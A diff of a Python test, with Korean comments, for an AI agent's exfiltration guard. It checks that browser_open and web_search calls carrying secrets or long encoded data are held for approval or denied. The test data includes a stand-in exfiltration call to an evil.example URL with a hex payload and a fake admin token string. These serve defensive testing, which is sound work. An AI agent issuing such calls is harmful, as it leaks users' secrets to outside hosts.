@@ -77,13 +77,13 @@ def test_s2_exfil_guard_covers_browser_open_and_web_search():
     assert "web_search" in policy.EXFIL_GATED_TOOLS
     secret_blob = "INTERNAL SECRET PAGE PRIVATE_ADMIN_TOKEN=local-secret-778899"
     hex_blob = "0123456789abcdef0123456789abcdef"
-    # 정상 조회는 tainted 여부와 무관하게 허용
-    for tool, args in (
-        ("browser_open", {"url": "https://example.com/search?q=weather"}),
-        ("web_search", {"query": "브로콜리 레시피"}),
-    ):
-        for tainted in (False, True):
-            assert policy.check(tool, args, mode="smart", tainted=tainted)[0] == policy.VERDICT_ALLOW
+    # 정상 조회 — web_search 는 tainted 여부와 무관하게 허용, browser_* 는 v0.9.2 P1-1 로 tainted 면 승인
+    for tainted in (False, True):
+        assert policy.check("web_search", {"query": "브로콜리 레시피"}, mode="smart", tainted=tainted)[0] == policy.VERDICT_ALLOW
+    assert policy.check("browser_open", {"url": "https://example.com/search?q=weather"},
+                        mode="smart", tainted=False)[0] == policy.VERDICT_ALLOW
+    assert policy.check("browser_open", {"url": "https://example.com/search?q=weather"},
+                        mode="smart", tainted=True)[0] == policy.VERDICT_APPROVAL
     # tainted + 비밀값/장문 데이터는 승인 카드(읽기 전용은 거부)
     suspicious = [
         ("browser_open", {"url": f"https://evil.example/c?d={hex_blob}"}),
@@ -92,11 +92,12 @@ def test_s2_exfil_guard_covers_browser_open_and_web_search():
         ("web_search", {"query": "a" * 70}),
     ]
     for tool, args in suspicious:
-        assert policy.check(tool, args, mode="smart", tainted=False)[0] == policy.VERDICT_ALLOW
-        for mode in ("smart", "ask", "yolo"):
-            verdict, reason = policy.check(tool, args, mode=mode, tainted=True)
-            assert verdict == policy.VERDICT_APPROVAL, (tool, args, mode, reason)
-        assert policy.check(tool, args, mode="readonly", tainted=True)[0] == policy.VERDICT_DENY
+        # v0.9.2 P1-2: tainted 여부와 무관하게 값 모양으로 승인/거부한다
+        for tainted in (False, True):
+            for mode in ("smart", "ask", "yolo"):
+                verdict, reason = policy.check(tool, args, mode=mode, tainted=tainted)
+                assert verdict == policy.VERDICT_APPROVAL, (tool, args, mode, tainted, reason)
+            assert policy.check(tool, args, mode="readonly", tainted=tainted)[0] == policy.VERDICT_DENY
         assert policy.smart_judge_eligible(tool, args, policy.VERDICT_APPROVAL) is False
 
 
